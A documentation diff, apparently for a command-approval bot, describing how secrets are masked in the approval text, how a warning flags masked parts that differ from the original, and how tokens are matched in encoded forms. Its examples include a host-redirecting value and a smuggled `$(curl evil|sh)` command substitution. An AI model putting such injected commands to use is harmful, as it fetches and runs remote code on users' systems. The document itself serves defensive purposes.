@@ -181,11 +181,10 @@ disabled sandbox.
   only a help and can be missing: the client decides which text is the host, for example in
   `ssh://a?token=...`, in an address without `://` and in a URL with a line break.
   **The guarantee is in the approval:** each one goes through `Session.ask`, which compares the
-  text for the phone with the original. If a part is hidden and the original has an `@`, or
-  a usual way to write one (`%40`, `\x40`, U+FF20), the first line is a warning that the hidden
-  part can change the address. It has no exemption, so a harmless command can get it too.
-  Other text of a host has no such line. Not seen: an `@` that comes from
-  outside the text, such as the value of a shell variable. The bot token and every env secret are also matched in
+  text for the phone with the original. If they differ, the first line is a warning: the hidden
+  part can change the address (`token=@evil/x,@y`) or what the command does
+  (`--token $(curl evil|sh)`). It has no exemption, so each approval with a hidden secret has
+  it. Other text of a host has no such line. The bot token and every env secret are also matched in
   their JSON-escaped, URL-encoded (`%3A`, lower-case hex, `+` for space) and
   base64 / base64url spellings (all three byte alignments inside a longer base64
   run). Token prefixes (`ghp_`, `glpat-`, `npm_`, `AIza`, `sk_live_` ...) match even
